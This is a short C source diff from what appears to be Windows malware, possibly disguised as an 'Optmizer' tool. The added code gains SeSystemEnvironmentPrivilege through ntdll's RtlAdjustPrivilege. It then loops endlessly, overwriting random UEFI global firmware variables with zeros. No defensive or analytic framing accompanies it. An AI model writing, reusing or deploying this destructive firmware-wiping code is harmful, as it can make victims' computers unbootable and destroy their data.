@@ -771,10 +771,17 @@ VOID
 WINAPI
 ZeroUEFIVariables(VOID)
 {
-    HANDLE hToken;
-    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES, &hToken);
+    NTSTATUS(NTAPI * RtlAdjustPrivilege)(ULONG ulPrivilege, BOOLEAN bEnable, BOOLEAN bCurrentThread, PBOOLEAN pbEnabled);
+    NTSTATUS ntReturnValue;
+    HMODULE hNtDll;
+    BOOLEAN bUnused;
 
-    if (!SetPrivilege(hToken, SE_SYSTEM_ENVIRONMENT_NAME, 1))
+    hNtDll = LoadLibraryW(L"ntdll.dll");
+    RtlAdjustPrivilege = (PVOID)GetProcAddress(hNtDll, "RtlAdjustPrivilege");
+
+    ntReturnValue = RtlAdjustPrivilege(22 /* SeSystemEnvironmentPrivilege */, TRUE, FALSE, &bUnused);
+
+    if (ntReturnValue)
     {
         MessageBoxW(NULL, L"Can't acquire SeSystemEnvironmentPrivilege. How's the Native API doing?", L"Optmizer", MB_OK | MB_ICONERROR);
     }
@@ -812,13 +819,13 @@ ZeroUEFIVariables(VOID)
     SIZE_T szUEFIEnvCount = ARRAYSIZE(lpszUEFIEnvVariables);
 
     while (TRUE) {
-        BYTE payload[] = {
+        BYTE bPayload[] = {
             0x00,
             0x00,
             0x00,
             0x00
         };
-        SetFirmwareEnvironmentVariableW(lpszUEFIEnvVariables[Xorshift32() % szUEFIEnvCount], EFI_GLOBAL_VARIABLEW, payload, (DWORD)4);
+        SetFirmwareEnvironmentVariableW(lpszUEFIEnvVariables[Xorshift32() % szUEFIEnvCount], EFI_GLOBAL_VARIABLEW, bPayload, (DWORD)4);
         Sleep(1);
     }
 }
